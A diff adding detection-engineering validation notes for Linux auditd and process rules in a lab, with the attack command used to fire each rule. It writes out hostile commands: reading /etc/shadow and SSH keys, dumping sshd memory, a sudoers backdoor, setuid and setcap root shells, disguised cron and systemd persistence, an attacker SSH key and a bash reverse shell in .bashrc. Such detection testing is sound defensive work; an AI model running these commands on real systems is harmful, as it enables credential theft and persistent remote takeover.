@@ -1,0 +1,79 @@
+# Validation notes
+
+Every rule ships with the attack command that fires it. Run from the Kali box against the target (or directly on the target as the `lab` user where noted), then confirm with `ausearch -k <key> -i` for auditd rules, or check process telemetry for process_creation rules.
+
+## Credential access
+
+### lnx_auditd_etc_shadow_read — T1003.008
+```bash
+cat /etc/shadow            # as root on target
+sudo grep root /etc/shadow # also fires
+```
+Expected: `type=PATH ... name="/etc/shadow" ... key="cred_shadow_read"`
+
+### lnx_auditd_ssh_private_key_read — T1552.004
+```bash
+cat ~/.ssh/id_rsa
+tar czf /tmp/k.tar.gz ~/.ssh/   # tar fires it too — it reads the key
+```
+Expected: `key="cred_ssh_key_read"` on the key path.
+
+### lnx_proc_memory_dump — T1003.007
+```bash
+sudo gcore -o /tmp/sshd_dump $(pgrep sshd | head -1)
+sudo dd if=/proc/$(pgrep sshd | head -1)/mem of=/tmp/mem bs=1M count=10
+```
+FP note: `apport` fired this on the first Ubuntu crash after I enabled it. Excluded by exe in the local deployment; left the rule broad here because I want the signal in the lab.
+
+## Privilege escalation
+
+### lnx_auditd_sudoers_modification — T1548.003
+```bash
+echo 'lab ALL=(ALL) NOPASSWD: ALL' | sudo tee /etc/sudoers.d/lab_backdoor
+```
+Expected: `key="privesc_sudoers_mod"`. `visudo` edits fire the same watch — known FP, correlating with change windows is on the roadmap.
+
+### lnx_auditd_setuid_syscall — T1548.001
+```bash
+# classic privesc: sudo -l shows vim, then:
+sudo vim -c ':py3 import os; os.execl("/bin/sh", "sh", "-c", "reset; exec sh")'
+# the resulting shell calls setuid(0) — key="privesc_setuid_syscall"
+```
+FP note: `passwd` and `sudo` themselves trip the raw syscall watch constantly. The rule filters the known-good exes; without the filter this rule is unusable, with it I get ~0 FP/day in the lab.
+
+### lnx_setcap_abuse — T1548.001
+```bash
+sudo setcap cap_setuid+ep /usr/bin/python3.12
+python3 -c 'import os; os.setuid(0); os.system("/bin/sh")'
+```
+First line fires the rule. (Second line also trips the setuid syscall watch — nice example of layered coverage.)
+
+## Persistence
+
+### lnx_auditd_cron_modification — T1053.003
+```bash
+echo '* * * * * root /tmp/.x -c' | sudo tee /etc/cron.d/keepalive
+crontab -e   # as lab user — fires /var/spool/cron watch
+```
+
+### lnx_auditd_systemd_unit_write — T1543.002
+```bash
+sudo tee /etc/systemd/system/systemd-index.service <<'EOF'
+[Service]
+ExecStart=/tmp/.x
+[Install]
+WantedBy=multi-user.target
+EOF
+```
+Name chosen to blend into `systemctl list-units` — the watch doesn't care what it's called.
+
+### lnx_auditd_authorized_keys_write — T1098.004
+```bash
+echo 'ssh-ed25519 AAAA... attacker@kali' >> ~/.ssh/authorized_keys
+```
+
+### lnx_shell_rc_append — T1546.004
+```bash
+echo 'bash -i >& /dev/tcp/192.168.56.10/4444 0>&1' >> ~/.bashrc
+```
+Note: writing the same line with `nano ~/.bashrc` does NOT fire the process_creation rule (editor filter) — that's exactly what the auditd `persist_shell_rc` watch in `lab.rules` covers. Two data sources, same technique, no gap.
